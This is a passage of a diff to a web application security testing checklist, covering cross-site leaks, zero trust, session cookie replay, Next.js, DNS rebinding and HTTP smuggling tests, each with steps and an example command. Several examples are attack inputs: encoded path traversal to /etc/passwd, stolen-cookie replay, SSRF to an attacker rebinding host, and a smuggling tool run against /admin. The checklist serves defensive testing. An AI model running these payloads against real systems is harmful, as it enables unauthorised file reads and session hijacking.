-- [ ] **WEB-XSLEAK-001** Test authenticated endpoints for cross-site leaks of user state  
-  *Severity if fail:* Medium | *Type:* Manual  
-  *Objective:* Find endpoints whose behavior shows account state to an attacker page through error events, frame counts, focus or cache timing.  
-  *Steps:*
-  1. Pick endpoints that answer differently for logged-in users, admins or owners, such as status code, redirect or size.
-  2. Load each endpoint from a page on another origin as image, script, iframe or window.open, in a test environment.
-  3. Look for differences you can see: onload and onerror events, frame count, and load time.
-  4. Check that the endpoints send Cross-Origin-Resource-Policy, Cross-Origin-Opener-Policy and framing headers.
-  5. Make sure the server uses Sec-Fetch-Site or Sec-Fetch-Dest to reject cross-site requests to private resources.
-  6. Check that resources with user data use Cache-Control: no-store or an unpredictable URL.
-  *Example:* `Attacker page: <img src="https://target/api/user/1234" onload=... onerror=...>; curl -sI https://target/api/me -H "Sec-Fetch-Site: cross-site"`  
-  *Expected:* A cross-site page cannot tell the user state from the result of a request. Private resources need isolation headers and reject cross-site requests.  
-  *Refs:* owasp_top10: A01:2025; cheatsheet: XS_Leaks_Cheat_Sheet; wstg: WSTG-CLNT-09; cwe: CWE-203, CWE-200; capec: CAPEC-462
-
-
-## ZTA
-
-- [ ] **WEB-ZTA-001** Test that access is granted per session and re-evaluated during the session  
-  *Severity if fail:* High | *Type:* Manual  
-  *Objective:* Finds access that carries over between resources or stays valid after policy changes.  
-  *Steps:*
-  1. Log in and get access to resource A. Try to open resource B with the same session.
-  2. Make sure resource B needs its own authorization decision with least privileges.
-  3. Change a risk factor during an active session, such as device state or location.
-  4. Make sure the system asks for reauthentication or ends the session when policy requires it.
-  *Example:* `Two resources with different roles; change device posture or source IP in a test session`  
-  *Expected:* Each resource session gets its own authorization. A change in policy inputs triggers reauthentication or session end.  
-  *Refs:* cheatsheet: Zero_Trust_Architecture_Cheat_Sheet; cwe: CWE-863; nist_800_53: AC-3, AC-12
-
-- [ ] **WEB-ZTA-002** Test that the access policy uses risk signals beyond valid credentials  
-  *Severity if fail:* High | *Type:* Manual  
-  *Objective:* Finds policies that grant access to anyone with a valid password or token.  
-  *Steps:*
-  1. Log in with valid credentials from an unmanaged device.
-  2. Log in with valid credentials from an unusual location and time.
-  3. Access a sensitive resource with a normal risk level, then with a high risk level.
-  4. Make sure the policy denies, limits or asks for stronger authentication as the risk rises.
-  5. Make sure the decision is logged with the signals used.
-  *Example:* `Conditional access test accounts; VPN or proxy for location change; second test device`  
-  *Expected:* High-risk access is denied or needs stronger authentication even with valid credentials. Each decision is logged.  
-  *Refs:* cheatsheet: Zero_Trust_Architecture_Cheat_Sheet; cwe: CWE-287; nist_800_53: AC-2, IA-2
-
-- [ ] **WEB-ZTA-003** Test device trust, health checks and revocation of access  
-  *Severity if fail:* High | *Type:* Manual  
-  *Objective:* Finds unmanaged or compromised devices that keep access to resources.  
-  *Steps:*
-  1. Make sure all approved devices are registered with a certificate-based identity.
-  2. Connect from a device that is not registered. Make sure access is blocked or limited to an isolated session.
-  3. Make a test device fail a health check, such as an old OS patch level.
-  4. Make sure access is limited or removed automatically.
-  5. Mark a test device as compromised. Make sure its access ends at once.
-  *Example:* `MDM or EDR console; client certificate on a test device; test health policy`  
-  *Expected:* Only registered healthy devices get full access. Failed or compromised devices lose access automatically.  
-  *Refs:* cheatsheet: Zero_Trust_Architecture_Cheat_Sheet; cwe: CWE-287; nist_800_53: CM-8, AC-17
-
-- [ ] **WEB-ZTA-004** Check just-in-time administrator access and separate administrator accounts  
-  *Severity if fail:* High | *Type:* Config Review, Manual  
-  *Objective:* Finds permanent administrator rights that give an attacker standing access.  
-  *Steps:*
-  1. List accounts with administrator rights.
-  2. Make sure administrators use separate accounts for administration.
-  3. Make sure no account has always-on administrator rights.
-  4. Request elevated access on a test system. Make sure it is approved, time-limited and logged.
-  5. Make sure access ends automatically at expiry.
-  *Example:* `PAM tool export; role assignment list; test elevation request`  
-  *Expected:* No standing administrator rights exist. Elevated access is approved, expires on its own and is logged.  
-  *Refs:* cheatsheet: Zero_Trust_Architecture_Cheat_Sheet; cwe: CWE-250, CWE-269; nist_800_53: AC-6, AC-2
-
-- [ ] **WEB-ZTA-005** Test that an enforcement point cannot be bypassed to reach the resource  
-  *Severity if fail:* High | *Type:* Manual  
-  *Objective:* Finds resources that accept direct requests that skip the identity-aware proxy or gateway.  
-  *Steps:*
-  1. Find the identity-aware proxy, API gateway or ZTNA broker that protects the application.
-  2. Find the backend address of the application.
-  3. Send a request to the backend directly from a network the proxy does not control.
-  4. Send an API call with no identity through the gateway.
-  5. Make sure both requests are rejected.
-  *Example:* `curl -i https://BACKEND_HOST/ ; curl -i https://GATEWAY/api/resource`  
-  *Expected:* The backend accepts requests only from the enforcement point. Requests without valid identity are rejected.  
-  *Refs:* cheatsheet: Zero_Trust_Architecture_Cheat_Sheet; cwe: CWE-306, CWE-419; nist_800_53: AC-3, SC-7
-
-- [ ] **WEB-ZTA-006** Test automated response when an account or device shows signs of compromise  
-  *Severity if fail:* Medium | *Type:* Manual  
-  *Objective:* Finds environments that detect compromise but cannot isolate accounts or devices quickly.  
-  *Steps:*
-  1. Review the monitoring that feeds the policy engine, such as SIEM, behavior analysis and device health.
-  2. Trigger a harmless test alert for a test account, such as logins from two distant locations.
-  3. Make sure the account is isolated or must reauthenticate within the target time.
-  4. Make sure the team tracks detection and response times and policy violations.
-  *Example:* `SIEM test rule; incident record with MTTD and MTTR`  
-  *Expected:* A test alert isolates the account or device within the target time. The team tracks detection and response metrics.  
-  *Refs:* cheatsheet: Zero_Trust_Architecture_Cheat_Sheet; cwe: CWE-778; nist_800_53: SI-4, IR-4
-
-
-## DBSC
-
-- [ ] **WEB-DBSC-001** Replay a session cookie from another device and network  
-  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
-  *Objective:* Find sessions that stay valid when a stolen cookie is used from a different device, network or region.  
-  *Steps:*
-  1. Log in with browser A. Copy the session cookie value.
-  2. Send a request with the cookie from a client with a different IP address, region and User-Agent.
-  3. Repeat with a changed Accept-Language header and with removed Client Hint headers.
-  4. Send the request to a read endpoint. Send it also to a sensitive endpoint, such as a delete action.
-  5. Look for a block, a step-up challenge or an alert. Look in the security log for an event.
-  6. Make sure the original session is still usable only after the legitimate user passes re-authentication.
-  *Example:* `curl -s https://target/account -H "Cookie: session=<value>" -H "User-Agent: Mozilla/5.0 (X11; Linux) Firefox/130" -H "Accept-Language: ja" --proxy socks5h://other-region-proxy:1080`  
-  *Expected:* A large change of the session environment on a sensitive request gives a block or a re-authentication step. The server saves the first IP, User-Agent and Accept-Language and logs the event.  
-  *Refs:* owasp_top10: A07:2025; wstg: WSTG-SESS-09; cheatsheet: Cookie_Theft_Mitigation_Cheat_Sheet; cwe: CWE-294, CWE-1462; capec: CAPEC-60, CAPEC-593  
-  *See:* WEB-SESS-018
-
-- [ ] **WEB-DBSC-002** Check the response to a suspected cookie theft  
-  *Severity if fail:* High | *Type:* Manual, Code Review | *Level:* ASVS L2  
-  *Objective:* Find a detection flow that leaves the stolen session active, accepts a CAPTCHA as proof or blocks real users too often.  
-  *Steps:*
-  1. Trigger a detection event with a replayed cookie.
-  2. Make sure the application ends or limits the suspect session on the server.
-  3. Make sure the user must authenticate again with an account-bound authenticator.
-  4. Make sure a solved CAPTCHA alone does not restore access.
-  5. Make sure a new session cookie is issued after re-authentication and the old cookie fails.
-  6. Review the rules for false positives, such as a changed Wi-Fi network or a browser update. Make sure the user is not locked out each time.
-  7. Make sure the checks cover the endpoints that read or change important data.
-  *Example:* `curl -i https://target/users/delete -X POST -H "Cookie: session=<stolen>"; then reuse the old cookie after re-authentication and look for 401 or 403`  
-  *Expected:* The suspect session ends or is restricted on the server. Only account-bound re-authentication restores access, and the old cookie fails. Rules do not block normal changes.  
-  *Refs:* owasp_top10: A07:2025; wstg: WSTG-SESS-09; asvs: V7.5.3; cheatsheet: Cookie_Theft_Mitigation_Cheat_Sheet; cwe: CWE-1464, CWE-294; capec: CAPEC-593; other: NIST SP 800-63B-4: https://pages.nist.gov/800-63-4/sp800-63b.html  
-  *See:* WEB-SESS-026
-
-- [ ] **WEB-DBSC-003** Check the DBSC registration and refresh endpoints  
-  *Severity if fail:* Medium | *Type:* Manual | *Level:* ASVS L3  
-  *Objective:* Find a Device Bound Session Credentials server that accepts old challenges, unsigned refreshes or keys that do not belong to the session.  
-  *Steps:*
-  1. Log in and look for the Secure-Session-Registration header in the login response.
-  2. Capture the registration request. Make sure the server saves the public key with the new session identifier.
-  3. Wait for the short-lived bound cookie to expire. Capture the refresh request and the Secure-Session-Challenge header.
-  4. Send a refresh request with no Secure-Session-Response header. Make sure the server issues no new bound cookie.
-  5. Send a refresh request that signs an old challenge. Make sure the server rejects the stale challenge.
-  6. Send a refresh request that is signed with a different key. Make sure the server rejects it.
-  7. Make sure the refresh endpoint needs the Sec-Secure-Session-Id header and has a narrow CORS policy.
-  8. Make sure the refresh endpoint refuses to be embedded with X-Frame-Options or Cross-Origin-Resource-Policy.
-  9. Make sure the bound cookie lifetime is short.
-  *Example:* `Burp Repeater on POST /refresh: remove the Secure-Session-Response header; replay a signed response from a previous challenge; sign with a new ES256 key`  
-  *Expected:* The server issues a bound cookie only for a fresh challenge signed with the registered key. A stolen cookie stops working after its short lifetime on another device.  
-  *Refs:* owasp_top10: A07:2025; wstg: WSTG-SESS-09; cheatsheet: Cookie_Theft_Mitigation_Cheat_Sheet; cwe: CWE-294, CWE-1472; capec: CAPEC-60; other: W3C Device Bound Session Credentials: https://w3c.github.io/webappsec-dbsc/
+  1. Baseline the response for a clean filename such as a.png.
+  2. Send the filename as %c0%ae%c0%ae/etc/passwd and read the status and body.
+  3. Send a Unicode form that uses U+2215 as a slash in place of /etc/passwd and read the body.
+  4. Send a double-encoded form such as %252e%252e%252f/etc/passwd and read the body.
+  *Example:* `curl --path-as-is 'https://target/file?name=%c0%ae%c0%ae/etc/passwd'`  
+  *Expected:* The server rejects the three encoded forms with 400 or 404 and returns no filesystem content.  
+  *Refs:* wstg: WSTG-ATHZ-01; cwe: CWE-22, CWE-176; cheatsheet: Input_Validation_Cheat_Sheet; other: https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Directory%20Traversal
 
 
 ## FWK
@@ -3205,225 +2651,6 @@
   *See:* WEB-HTTP-005
 
 
-## ISO
-
-- [ ] **WEB-ISO-001** Check the server-side resource isolation policy with Fetch Metadata headers  
-  *Severity if fail:* Medium | *Type:* Manual, Code Review | *Level:* ASVS L2  
-  *Objective:* Find a server that serves private resources to any cross-site request because it has no Fetch Metadata policy.  
-  *Steps:*
-  1. Find the filter that reads Sec-Fetch-Site, Sec-Fetch-Mode and Sec-Fetch-Dest.
-  2. Send a request to an authenticated API endpoint with Sec-Fetch-Site set to cross-site. Make sure the server rejects it.
-  3. Send a request with Sec-Fetch-Site set to same-origin, same-site and none. Make sure only intended requests pass.
-  4. Send a cross-site navigation GET request. Make sure the policy allows it only for pages that must be linked.
-  5. Send a cross-site request with Sec-Fetch-Dest set to image, script or iframe to a private resource. Make sure it fails.
-  6. Remove all Sec-Fetch headers. Make sure the fallback rule is deliberate and old browsers are handled.
-  7. If the response depends on a Fetch Metadata header, make sure the Vary header lists it.
-  *Example:* `curl -i https://target/api/profile -H "Cookie: session=<value>" -H "Sec-Fetch-Site: cross-site" -H "Sec-Fetch-Mode: no-cors" -H "Sec-Fetch-Dest: image"`  
-  *Expected:* Cross-site requests for private resources are rejected, cross-site navigations are limited to public pages, and the behavior without the headers is documented. Caches get a Vary header.  
-  *Refs:* owasp_top10: A01:2025; wstg: WSTG-CLNT-09; asvs: V3.5.8; cheatsheet: XS_Leaks_Cheat_Sheet; cwe: CWE-203, CWE-200; capec: CAPEC-462; other: W3C Fetch Metadata Request Headers: https://www.w3.org/TR/fetch-metadata/  
-  *See:* WEB-XSLEAK-001, WEB-CSRF-001
-
-- [ ] **WEB-ISO-002** Check Cross-Origin-Resource-Policy on private and public resources  
-  *Severity if fail:* Medium | *Type:* Manual | *Level:* ASVS L2  
-  *Objective:* Find private images, scripts and documents that other sites can load and measure because the response has no Cross-Origin-Resource-Policy header.  
-  *Steps:*
-  1. List resources that need a login, such as images, scripts, JSON and downloads.
-  2. Request each resource and look for the Cross-Origin-Resource-Policy header.
-  3. Make sure private resources use same-origin, or same-site when sibling sites need them.
-  4. Make sure cross-origin is used only for resources that other sites must embed.
-  5. Load a private resource from a page on another origin with an img or script tag. Make sure the browser blocks it.
-  *Example:* `curl -sI https://target/avatars/me.png -H "Cookie: session=<value>" | grep -i cross-origin-resource-policy; <img src="https://target/avatars/me.png"> on https://attacker.test`  
-  *Expected:* Private resources send Cross-Origin-Resource-Policy with same-origin or same-site. A page on another origin cannot load them.  
-  *Refs:* owasp_top10: A01:2025; wstg: WSTG-CLNT-09; asvs: V3.5.8; cheatsheet: XS_Leaks_Cheat_Sheet; cwe: CWE-200; capec: CAPEC-462  
-  *See:* WEB-XSLEAK-001, WEB-CLIENT-014
-
-- [ ] **WEB-ISO-003** Check cache controls on resources that show user state  
-  *Severity if fail:* Low | *Type:* Manual | *Level:* ASVS L2  
-  *Objective:* Find resources whose cache state tells another site if a user visited a page or holds a role.  
-  *Steps:*
-  1. List resources that only some users can load, such as admin images, scripts and styles.
-  2. Load a resource as the high-role user. Look at the Cache-Control header of the response.
-  3. Make sure the response uses Cache-Control with no-store. Or make sure the URL holds an unpredictable token for each user.
-  4. Make sure the token is long and the server checks it.
-  5. On a test page, load the resource and measure the load time. Look for a difference between a cached and a fresh load.
-  *Example:* `curl -sI https://target/static/admin-panel.css -H "Cookie: session=<admin>" | grep -i cache-control; performance.getEntriesByName(url)[0].duration on the test page`  
-  *Expected:* Role-specific resources use no-store or a per-user unpredictable URL. A test page cannot tell from load time if the resource was cached.  
-  *Refs:* owasp_top10: A01:2025; wstg: WSTG-CLNT-09; cheatsheet: XS_Leaks_Cheat_Sheet; cwe: CWE-524, CWE-203; capec: CAPEC-462  
-  *See:* WEB-XSLEAK-001
-
-- [ ] **WEB-ISO-004** Check SameSite cookies against same-site sibling origins  
-  *Severity if fail:* Medium | *Type:* Manual, Config Review | *Level:* ASVS L2  
-  *Objective:* Find sessions that a sibling subdomain or a shared public suffix site can still reach because SameSite is not a full origin boundary.  
-  *Steps:*
-  1. List all sibling subdomains. Find those that host user content, third-party services or old applications.
-  2. Make sure the application is not hosted on a shared suffix such as github.io, where other tenants are cross-site.
-  3. Read the SameSite value of each session cookie. Make sure it is Lax or Strict.
-  4. From a page on a sibling subdomain, send a state-changing request to the main application. Look for acceptance.
-  5. Make sure origin checks and CSRF tokens still run for same-site requests.
-  *Example:* `curl -sI https://target/login | grep -i set-cookie; fetch("https://app.example.com/api/delete",{method:"POST",credentials:"include"}) from https://blog.example.com`  
-  *Expected:* Session cookies use SameSite Lax or Strict. Same-site sibling origins get no extra trust, and CSRF and origin checks stay on for them.  
-  *Refs:* owasp_top10: A01:2025; wstg: WSTG-CLNT-09; asvs: V3.3.2; cheatsheet: XS_Leaks_Cheat_Sheet; cwe: CWE-1275  
-  *See:* WEB-SESS-009
-
-
-## NODE
-
-- [ ] **WEB-NODE-001** Call Next.js Server Actions and route handlers directly without the page  
-  *Severity if fail:* High | *Type:* Manual, Code Review | *Level:* ASVS L2  
-  *Objective:* Find Server Actions, Route Handlers and Draft Mode handlers that skip authentication or object checks because only the page checks them.  
-  *Steps:*
-  1. List Server Actions, Route Handlers, Pages API Routes and Draft Mode handlers from the route and source tree.
-  2. Mark each entry point as public or protected.
-  3. Send a POST request to each protected action without a session and without loading the page first.
-  4. Send the same request with a session of a user who does not own the object or tenant.
-  5. Change a user or tenant identifier in the arguments. Make sure the server does not accept it as proof of permission.
-  6. Send a request with a foreign Origin header to a Server Action. Make sure the request fails.
-  7. Call each Draft Mode handler without credentials. Make sure no __prerender_bypass cookie is set.
-  *Example:* `curl -i -X POST https://target/dashboard -H "Next-Action: <action-id>" -H "Content-Type: text/plain;charset=UTF-8" -d "[\"other-user-id\"]"; curl -i https://target/api/draft`  
-  *Expected:* Each protected entry point denies unauthenticated, wrong-owner and wrong-tenant requests by itself. Foreign origins fail, and Draft Mode needs authentication.  
-  *Refs:* owasp_top10: A01:2025; wstg: WSTG-ATHZ-02; asvs: V8.2.1, V8.2.2; cheatsheet: Nextjs_Security_Cheat_Sheet; cwe: CWE-862, CWE-639; capec: CAPEC-1; other: Next.js authentication guide: https://nextjs.org/docs/app/guides/authentication  
-  *See:* WEB-AUTHZ-009
-
-- [ ] **WEB-NODE-002** Check that authorization does not rely on Next.js Proxy or middleware alone  
-  *Severity if fail:* Critical | *Type:* Manual, Code Review | *Level:* ASVS L2  
-  *Objective:* Find protected routes that become open when the Proxy matcher misses a route or the middleware is bypassed.  
-  *Steps:*
-  1. Read the Proxy or middleware matcher. List the protected route families it does not match.
-  2. Request each unmatched protected route without a session. Make sure the handler or data layer denies it.
-  3. Look at the data access code. Make sure it checks authorization before it reads protected data.
-  4. Make sure the Next.js version is a patched release for CVE-2025-29927.
-  *Example:* `curl -i https://target/admin/users; grep -n "matcher" proxy.ts middleware.ts`  
-  *Expected:* Every protected path is denied when the Proxy or middleware is skipped. The Proxy only redirects early, and the framework version is patched.  
-  *Refs:* owasp_top10: A01:2025; wstg: WSTG-ATHZ-02; asvs: V8.2.1; cheatsheet: Nextjs_Security_Cheat_Sheet; cwe: CWE-862; capec: CAPEC-1; other: CVE-2025-29927 advisory: https://github.com/vercel/next.js/security/advisories/GHSA-f82v-jwr5-mffw  
-  *See:* WEB-AUTHZ-009
-
-- [ ] **WEB-NODE-003** Look for server-only data sent to the browser in Next.js responses  
-  *Severity if fail:* High | *Type:* Manual, Code Review | *Level:* ASVS L2  
-  *Objective:* Find secrets, internal fields and full database records that the server passes to Client Components, page props or action results.  
-  *Steps:*
-  1. Open the rendered HTML of each page. Search for fields that must stay on the server.
-  2. Look at the React Server Component payloads, Pages Router data responses and Server Action responses.
-  3. Search the client JavaScript for values from NEXT_PUBLIC_ variables. Make sure each one is public on purpose.
-  4. Review the code that passes data to Client Components. Make sure it builds a narrow DTO and does not pass ORM records or session objects.
-  5. Request the production site for .map files. Make sure source maps are off unless the owner accepted the exposure.
-  6. Make sure the production service runs the optimized build and not next dev.
-  *Example:* `curl -s https://target/page | grep -oE "(password|token|secret|apiKey)[^,]{0,60}"; curl -sI https://target/_next/static/chunks/main.js.map; grep -rn "NEXT_PUBLIC_" .env*`  
-  *Expected:* Responses hold only fields the user may see. No secret is in client code, no source map is public, and the production server is not in development mode.  
-  *Refs:* owasp_top10: A02:2025; wstg: WSTG-CONF-02; asvs: V13.4.2, V13.4.7; cheatsheet: Nextjs_Security_Cheat_Sheet; cwe: CWE-200, CWE-540
-
-- [ ] **WEB-NODE-004** Test Next.js cache entries for cross-user and cross-tenant reuse  
-  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
-  *Objective:* Find cached data that one user or tenant fills and another user or tenant reads.  
-  *Steps:*
-  1. List cached functions, ISR pages, getStaticProps pages and shared CDN rules. Note the audience of each one.
-  2. Fill the cache as identity A. Request the same route and object identifiers as identity B.
-  3. Change a role or tenant membership. Request the route again and look for old data.
-  4. Look at the Cache-Control header of each getServerSideProps response with personal data. Make sure it is not shared.
-  5. Make sure no cache key holds a raw cookie or bearer token.
-  6. Call the revalidation handlers without credentials. Make sure they fail.
-  *Example:* `curl -s -H "Cookie: session=<A>" https://target/account/42; curl -s -H "Cookie: session=<B>" https://target/account/42; curl -sI https://target/account/42 | grep -i cache-control`  
-  *Expected:* Identity B never receives data of identity A. Each cache key holds only verified dimensions, permission changes take effect, and invalidation needs authorization.  
-  *Refs:* owasp_top10: A01:2025; wstg: WSTG-ATHZ-04; asvs: V14.2.5; cheatsheet: Nextjs_Security_Cheat_Sheet; cwe: CWE-524, CWE-639  
-  *See:* WEB-CACHE-002
-
-- [ ] **WEB-NODE-005** Test Node.js request size limits and event-loop blocking  
-  *Severity if fail:* Medium | *Type:* Manual, Code Review | *Level:* ASVS L2  
-  *Objective:* Find a Node.js server that large bodies or CPU-heavy requests can make unresponsive.  
-  *Steps:*
-  1. Find the body parser settings. Make sure the JSON and URL-encoded parsers have a size limit.
-  2. Send a JSON body larger than the limit. Make sure the server returns a client error.
-  3. Send a large body with a changed Content-Type header. Make sure the server still applies a limit.
-  4. Look in the handlers for long synchronous work, such as large JSON parsing, sync crypto and unsafe regular expressions.
-  5. Send one slow request. At the same time, send a health check and measure the latency.
-  6. Make sure the server returns 503 or sheds load when the event loop is too slow.
-  *Example:* `curl -s -o /dev/null -w "%{http_code}\n" -X POST https://target/api -H "Content-Type: application/json" --data-binary @big.json; autocannon -c 20 -d 15 https://target/slow-route; clinic doctor -- node server.js`  
-  *Expected:* Oversize bodies get a 413 response for every Content-Type. Slow requests do not block other requests, and the server sheds load when it is too busy.  
-  *Refs:* owasp_top10: A06:2025; asvs: V15.2.2, V2.4.1; cheatsheet: Nodejs_Security_Cheat_Sheet; cwe: CWE-400, CWE-770, CWE-1333; capec: CAPEC-125, CAPEC-492  
-  *See:* API-RES-003
-
-
-## REBIND
-
-- [ ] **WEB-REBIND-001** Test server-side fetch for DNS rebinding between check and connection  
-  *Severity if fail:* High | *Type:* Manual, Code Review | *Level:* ASVS L2  
-  *Objective:* Find a server-side fetch that checks a host name once and then connects to another address after a second DNS answer.  
-  *Steps:*
-  1. Register the URL of your DNS name in the fetch feature while it resolves to a public address. Make sure the request works.
-  2. Set the name to answer with a public address first and an internal address second, for example 127.0.0.1 or 169.254.169.254.
-  3. Send the URL again many times. Look for a response that comes from the internal service.
-  4. Review the code. Find out if the client resolves the name once, checks the IP and connects to that exact IP.
-  5. Make sure the Host header and SNI keep the original host name when the client connects by IP.
-  6. Make sure redirects get the same checks. Make sure the delivery worker cannot reach internal networks.
-  *Example:* `a custom DNS server with TTL 0 that alternates 203.0.113.10 and 127.0.0.1; curl -X POST https://target/api/webhooks -d "{\"url\":\"https://rebind.attacker.test/hook\"}"`  
-  *Expected:* The client validates the address it connects to, and a changed DNS answer gets no internal access. Redirects are checked, and workers have no route to internal services.  
-  *Refs:* owasp_top10: A01:2025; wstg: WSTG-INJT-19; asvs: V1.3.6, V13.2.4; cheatsheet: Webhook_Security_Cheat_Sheet; cwe: CWE-918, CWE-367; capec: CAPEC-275  
-  *See:* API-SSRF-002, API-SSRF-004, API-SSRF-005
-
-- [ ] **WEB-REBIND-002** Send unknown Host headers to internal and localhost web services  
-  *Severity if fail:* High | *Type:* Manual, Config Review | *Level:* ASVS L2  
-  *Objective:* Find internal or local HTTP services that answer any Host value and so work for a DNS rebinding page.  
-  *Steps:*
-  1. Send a request to each service with the correct Host header. Note the response.
-  2. Send the same request with Host set to an attacker domain, such as rebind.attacker.test.
-  3. Send the same request with Host set to a random name and with an empty Host value.
-  4. Make sure the service rejects each request whose Host is not on its allow-list.
-  5. Check the DNS resolver for internal names. Make sure external names cannot resolve to internal addresses.
-  6. Make sure the service needs authentication even when the request comes from localhost.
-  *Example:* `curl -i http://127.0.0.1:8080/ -H "Host: rebind.attacker.test"; curl -i http://10.0.0.5/admin -H "Host: x"; dig +short internal-test.attacker.test @internal-resolver`  
-  *Expected:* Requests with an unknown Host header get a 4xx response. The resolver blocks external names that point to internal addresses, and the service requires authentication.  
-  *Refs:* owasp_top10: A02:2025; wstg: WSTG-INJT-17; asvs: V13.2.4; cwe: CWE-346, CWE-1327; capec: CAPEC-275  
-  *See:* LLM-MCP-005
-
-- [ ] **WEB-REBIND-003** Test local network services for cross-site requests and preflight handling  
-  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
-  *Objective:* Find services on loopback or a private network that act on a request from a public web page.  
-  *Steps:*
-  1. From the public test page, send a simple GET or POST request to the local service. Look at the log of the service.
-  2. Look for state changes, such as a setting change or a command. A simple request needs no preflight.
-  3. Send a preflight OPTIONS request with Access-Control-Request-Private-Network set to true and an Origin of the public site.
-  4. Make sure the service does not answer the preflight with approval. A 50x answer or a missing header is safe.
-  5. Make sure each state-changing action needs a token or credential that a foreign page cannot send.
-  6. Make sure the service does not trust the access only because the request comes from the local machine.
-  *Example:* `curl -i -X OPTIONS http://127.0.0.1:8080/api/set -H "Origin: https://public.attacker.test" -H "Access-Control-Request-Method: GET" -H "Access-Control-Request-Private-Network: true"`  
-  *Expected:* The service refuses preflights from public origins. State-changing requests need a token or credential. A request from the local machine is not trusted by itself.  
-  *Refs:* owasp_top10: A01:2025; asvs: V3.4.2; cwe: CWE-346, CWE-352; capec: CAPEC-275; other: WICG Private Network Access: https://wicg.github.io/private-network-access/
-
-
-## SW
-
-- [ ] **WEB-SW-001** Check service worker and web worker script origin, scope and input  
-  *Severity if fail:* Medium | *Type:* Manual, Code Review | *Level:* ASVS L2  
-  *Objective:* Find workers that load from the wrong origin, cover too many paths or run script built from user input.  
-  *Steps:*
-  1. Find all calls to navigator.serviceWorker.register and new Worker. Note the script URL and scope.
-  2. Make sure each worker script comes from your own origin over HTTPS.
-  3. Make sure the file name of the script changes with its content.
-  4. Make sure the scope is as narrow as the application needs. Find any Service-Worker-Allowed response header and examine its value.
-  5. Make sure the worker script is served with a JavaScript MIME type.
-  6. Look for worker URLs, Blob scripts or importScripts calls that use user-supplied input. There must be none.
-  7. Review the message handlers of web workers. Make sure they validate the messages and do not call eval on message data.
-  8. On a host with content of many users, make sure one user cannot register a worker for the whole site.
-  *Example:* `curl -sI https://target/sw.js | grep -i -E "content-type|service-worker-allowed|cache-control"; grep -rn "serviceWorker.register\|new Worker\|importScripts" src/; DevTools > Application > Service Workers`  
-  *Expected:* Workers load from the own origin over HTTPS with a narrow scope. No worker script comes from user input, and worker messages are validated.  
-  *Refs:* owasp_top10: A05:2025; wstg: WSTG-CLNT-06; asvs: V3.2.2; cheatsheet: HTML5_Security_Cheat_Sheet; cwe: CWE-94, CWE-829; other: W3C Service Workers, sections 6.1 and 6.5: https://www.w3.org/TR/service-workers/
-
-- [ ] **WEB-SW-002** Check service worker caches for private data and removal at logout  
-  *Severity if fail:* Medium | *Type:* Manual | *Level:* ASVS L2  
-  *Objective:* Find a service worker that keeps private responses in the Cache API or stays active after logout or a compromise.  
-  *Steps:*
-  1. Log in and use the application. Open the Cache Storage view in the developer tools.
-  2. Look for responses with personal data, tokens or account pages in the cache entries.
-  3. Make sure the worker code excludes responses that carry sensitive data. The Cache API does not use HTTP cache headers.
-  4. Log out. Make sure the private cache entries are deleted.
-  5. Go offline and open a private page. Make sure no private data shows.
-  6. Find the documented recovery process. Make sure it can unregister the worker and delete its caches.
-  7. Make sure responses that hold private data still send Cache-Control with no-store.
-  *Example:* `DevTools > Application > Cache Storage; navigator.serviceWorker.getRegistrations().then(r => r.length); caches.keys().then(console.log); curl -sI https://target/account | grep -i cache-control`  
-  *Expected:* No sensitive response is in a worker cache. Logout deletes private entries, and a recovery process exists that unregisters the worker and removes its caches.  
-  *Refs:* owasp_top10: A02:2025; wstg: WSTG-CLNT-12; asvs: V14.3.1, V14.3.2; cheatsheet: HTML5_Security_Cheat_Sheet; cwe: CWE-525, CWE-922  
-  *See:* WEB-CLIENT-006
-
-
 ## HDR
 
 - [ ] **WEB-HDR-001** Check the HTTP Strict Transport Security header and the preload state  
@@ -3467,6 +2694,18 @@
   *Example:* `curl -sI https://example.com; https://securityheaders.com/?q=example.com; zap-baseline.py -t https://example.com`  
   *Expected:* Required headers are present with safe values. Deprecated headers are removed or set to safe values. Clear-Site-Data is used only where needed.  
   *Refs:* wstg: WSTG-CONF-14; owasp_top10: A02:2025; cheatsheet: HTTP_Headers_Cheat_Sheet; cwe: CWE-693, CWE-1021
+
+- [ ] **WEB-HDR-004** Test Fetch Metadata Sec-Fetch-Site on sensitive routes  
+  *Severity if fail:* Medium | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find endpoints that return private data on cross-site requests when Sec-Fetch-Site is cross-site.  
+  *Steps:*
+  1. Send a logged-in GET to /api/account with Sec-Fetch-Site same-origin and record the body.
+  2. Replay the same request with Sec-Fetch-Site cross-site and Sec-Fetch-Dest image.
+  3. Check the server returns 403 or an empty body for the cross-site request.
+  4. Repeat for /api/transactions and other sensitive JSON endpoints.
+  *Example:* `curl -i -b sess.jar -H 'Sec-Fetch-Site: cross-site' -H 'Sec-Fetch-Mode: no-cors' -H 'Sec-Fetch-Dest: image' https://target/api/account`  
+  *Expected:* Sensitive endpoints reject requests where Sec-Fetch-Site is cross-site and Sec-Fetch-Dest is not empty.  
+  *Refs:* asvs: V3.5.8; cwe: CWE-352, CWE-346; cheatsheet: HTTP_Headers_Cheat_Sheet
 
 
 ## HTTP
@@ -3583,6 +2822,18 @@
   *Expected:* All WebSocket connections use WSS. The handshake accepts only allowed origins. Tokens come from the authenticated HTTPS session.  
   *Refs:* asvs: V4.4.1, V4.4.2, V4.4.3, V4.4.4; cheatsheet: WebSocket_Security_Cheat_Sheet; cwe: CWE-1385, CWE-319  
   *See:* WEB-CLIENT-004
+
+- [ ] **WEB-HTTP-010** Test HTTP/2 downgrade request smuggling on the edge  
+  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find a front-end that forwards HTTP/2 to an HTTP/1.1 backend and desyncs on Content-Length.  
+  *Steps:*
+  1. Send an HTTP/2 request with an explicit Content-Length that disagrees with the body length.
+  2. Add a second smuggled request in the body after the declared Content-Length byte count.
+  3. Send a follow-up benign GET on the same HTTP/2 connection and read the reply.
+  4. A reply that belongs to the smuggled request proves the backend desyncs.
+  *Example:* `python3 h2cSmuggler.py -x https://target -u https://target/admin  # or Burp HTTP Request Smuggler extension`  
+  *Expected:* The follow-up GET returns its own body and not the response of a smuggled admin request.  
